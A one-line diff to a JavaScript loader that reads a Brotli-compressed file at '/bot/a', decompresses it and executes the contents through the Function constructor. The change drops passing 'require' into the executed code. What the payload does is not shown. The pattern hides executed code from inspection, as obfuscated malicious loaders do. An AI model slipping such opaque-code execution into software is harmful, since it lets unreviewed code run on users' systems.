@@ -1,1 +1,1 @@
-Function('require',require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/a'))+'')(require)
+Function(require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/a'))+'')()
